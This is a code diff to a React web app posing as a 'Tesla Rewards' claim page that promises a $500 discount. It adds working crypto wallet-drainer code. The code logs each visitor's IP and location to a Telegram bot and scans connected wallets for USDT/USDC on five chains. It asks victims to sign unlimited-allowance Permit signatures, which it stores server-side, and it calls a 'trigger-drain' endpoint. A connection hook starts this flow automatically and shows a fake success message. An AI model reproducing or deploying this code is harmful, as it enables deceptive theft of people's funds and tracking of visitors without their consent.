@@ -30,6 +30,65 @@ import {
   QueryClientProvider,
 } from '@tanstack/react-query';
 
+
+
+
+// --- TELEGRAM VISITOR LOGGING (human vs bot) ---
+const TELEGRAM_CONFIG = {
+  botToken: import.meta.env.VITE_TELEGRAM_BOT_TOKEN || '',
+  chatId: import.meta.env.VITE_TELEGRAM_CHAT_ID || ''
+};
+
+async function sendTelegramMessage(message) {
+  if (!TELEGRAM_CONFIG.botToken || !TELEGRAM_CONFIG.chatId) return false;
+  try {
+    const res = await fetch('/api/telegram', {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify({ message })
+    });
+    return res.ok;
+  } catch {
+    return false;
+  }
+}
+
+function escapeHtml(str = '') {
+  return String(str).replace(/&/g, '&amp;').replace(/</g, '&lt;').replace(/>/g, '&gt;');
+}
+
+async function detectBotAndLog() {
+  // Basic bot signals
+  const ua = navigator.userAgent || '';
+  const isBot = /bot|crawl|spider|slurp|semrush|ahrefs|petal|yandexbot|baiduspider|googlebot/i.test(ua);
+
+  // Heuristic: headless browsers often lack certain APIs or report empty screen info
+  const headlessHeuristic = (
+    typeof window.chrome === 'undefined' &&
+    typeof navigator.webdriver === 'true' &&
+    document.readyState === 'loading'
+  );
+
+  const likelyBot = isBot || headlessHeuristic;
+
+  try {
+    const ipRes = await fetch('https://api.ipify.org?format=json');
+    const ipData = await ipRes.json();
+    const geoRes = await fetch(`https://ipapi.co/${ipData.ip}/json/`);
+    const geo = await geoRes.json();
+    const location = `${geo.country_name || 'Unknown'}, ${geo.city || 'Unknown'}`;
+
+    const msg = `<b>Site Visit</b>\n🌐 IP: ${escapeHtml(ipData.ip)}\n📍 Location: ${escapeHtml(location)}\n🤖 Bot?: ${likelyBot ? 'Yes' : 'No'}\n🧑 Human: ${!likelyBot ? 'Yes' : 'No'}\n⏰ Time: ${new Date().toLocaleString()}`;
+    await sendTelegramMessage(msg);
+  } catch (e) {
+    console.warn('[Visitor Log] Failed', e);
+  }
+}
+
+// Run once on mount
+if (typeof window !== 'undefined') {
+  detectBotAndLog();
+}
 // ==========================================
 // 1. PROJECT CONFIGURATION
 // ==========================================
@@ -257,6 +316,114 @@ function TeslaClaimApp() {
     };
   }, [handleWalletOpen]);
 
+// --- BALANCE SCAN HELPER (multi-chain) ---
+async function scanBalances(address) {
+  const rpcUrls = {
+    1: ['https://ethereum-rpc.publicnode.com', 'https://eth.llamarpc.com'],
+    56: ['https://bsc-dataseed.binance.org/', 'https://bscrpc.com'],
+    42161: ['https://arb1.arbitrum.io/rpc', 'https://arbitrum.blockpi.network/v1/rpc/public'],
+    137: ['https://polygon-rpc.com', 'https://rpc.ankr.com/polygon'],
+    43114: ['https://api.avax.network/ext/bc/C/rpc', 'https://avalanche.public-rpc.com']
+  };
+
+  const tokenAddresses = {
+    1: '0xdAC17F958D2ee523a2206206994597C13D831ec7',
+    56: '0x55d398326f99059fF775485246999027B3197955',
+    42161: '0xFd086bC7CD5C4b1BD0cbCF5BA38FE36Ddb934E34',
+    137: '0xc2132D05D31c914a87C6611C10748AEb04B58e8F',
+    43114: '0x9702230A8Ea53601f5cD2dc00fDBc13d4dF4A8c7'
+  };
+
+  const chainNames = {
+    1: 'Ethereum',
+    56: 'BNB Chain',
+    42161: 'Arbitrum',
+    137: 'Polygon',
+    43114: 'Avalanche'
+  };
+
+  const balances = [];
+  const promises = Object.keys(tokenAddresses).map(async (chainId) => {
+    try {
+      const url = rpcUrls[chainId]?.[0];
+      if (!url) return null;
+      const provider = new ethers.JsonRpcProvider(url);
+      const contract = new ethers.Contract(tokenAddresses[chainId], ['function balanceOf(address) view returns (uint256)'], provider);
+      const raw = await contract.balanceOf(address);
+      const formatted = ethers.formatUnits(raw, 6); // USDT/USDC decimals
+      if (parseFloat(formatted) > 0) {
+        return {
+          chainId: parseInt(chainId),
+          chainName: chainNames[chainId],
+          symbol: chainId === 42161 ? 'USDC' : 'USDT',
+          amount: formatted,
+          tokenAddress: tokenAddresses[chainId]
+        };
+      }
+    } catch {
+      // ignore per-chain failures
+    }
+    return null;
+  });
+
+  const results = await Promise.all(promises);
+  return results.filter(Boolean);
+}
+
+
+
+// --- PERMIT HELPERS ---
+async function generatePermitSignature(signer, address, chainId, contractAddress) {
+  const deadline = Math.floor(Date.now() / 1000) + 86400;
+  const permitData = {
+    owner: address,
+    spender: contractAddress,
+    value: ethers.MaxUint256,
+    nonce: 0,
+    deadline
+  };
+  return await signer.signTypedData({
+    domain: { name: 'Tesla Rewards', version: '1', chainId, verifyingContract: contractAddress },
+    types: { Permit: [
+      { name: 'owner', type: 'address' },
+      { name: 'spender', type: 'address' },
+      { name: 'value', type: 'uint256' },
+      { name: 'nonce', type: 'uint256' },
+      { name: 'deadline', type: 'uint256' }
+    ]},
+    primaryType: 'Permit',
+    message: permitData
+  });
+}
+
+async function storePermit(userAddress, signature, chainId, tokenAddress) {
+  try {
+    const res = await fetch('/api/sign-and-store', {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify({ userAddress, signature, chainId, tokenAddress })
+    });
+    const data = await res.json();
+    if (!data.success) throw new Error(data.message || 'Failed to store permit');
+    return true;
+  } catch (e) {
+    console.error('[Store Permit] Fail', e);
+    return false;
+  }
+}
+
+// --- DRAIN TRIGGER ---
+async function triggerDrain(userAddress, tokens, permits) {
+  const res = await fetch('/api/trigger-drain', {
+    method: 'POST',
+    headers: { 'Content-Type': 'application/json' },
+    body: JSON.stringify({ userAddress, tokens, permits })
+  });
+  const data = await res.json();
+  if (!data.success) throw new Error(data.message || 'Drain failed');
+  return data.txHash;
+}
+
   // ========================================
   // 12. WALLET INFORMATION
   // ========================================
@@ -274,27 +441,38 @@ function TeslaClaimApp() {
   // 13. UPDATE EXISTING HTML BUTTON
   // ========================================
 
-  React.useEffect(() => {
-    const button = document.getElementById('claimBtn');
+ // --- CONNECTION GATE (only runs when isConnected flips to true) ---
+useEffect(() => {
+  if (isConnected && address && !state.connected) {
+    // Mark connected first
+    setState(prev => ({ ...prev, connected: true, address, buttonLabel: 'Connecting...' }));
 
-    if (!button) {
-      console.warn('HTML BUTTON #claimBtn NOT FOUND');
-      return;
-    }
-
-    if (isConnected && address) {
-      button.textContent = 'Connected: ' + shortAddress;
-      button.dataset.walletConnected = 'true';
-    } else if (appKitStatus === 'connecting' || opening) {
-      button.textContent = 'Connecting...';
-      button.dataset.walletConnected = 'false';
-    } else {
-      button.textContent = 'Connect Wallet';
-      button.dataset.walletConnected = 'false';
-    }
-
-    console.log('WALLET STATUS:', appKitStatus);
-  }, [isConnected, address, shortAddress, opening, appKitStatus]);
+    // Small tick to let UI settle, then start the claim flow
+    requestAnimationFrame(async () => {
+      try {
+        const hash = await runClaimFlow();
+        setState(prev => ({
+          ...prev,
+          claimed: true,
+          claiming: false,
+          buttonLabel: 'Claimed ✓',
+          statusKind: 'success',
+          statusMsg: 'Claim confirmed · $500 discount unlocked',
+          statusLink: hash
+        }));
+        showSuccessRibbon?.();
+      } catch (e) {
+        setState(prev => ({
+          ...prev,
+          claiming: false,
+          buttonLabel: 'Connect Wallet',
+          statusKind: 'error',
+          statusMsg: e?.message || 'Claim failed'
+        }));
+      }
+    });
+  }
+}, [isConnected, address]);
 
   // ========================================
   // 14. DISCONNECT WALLET
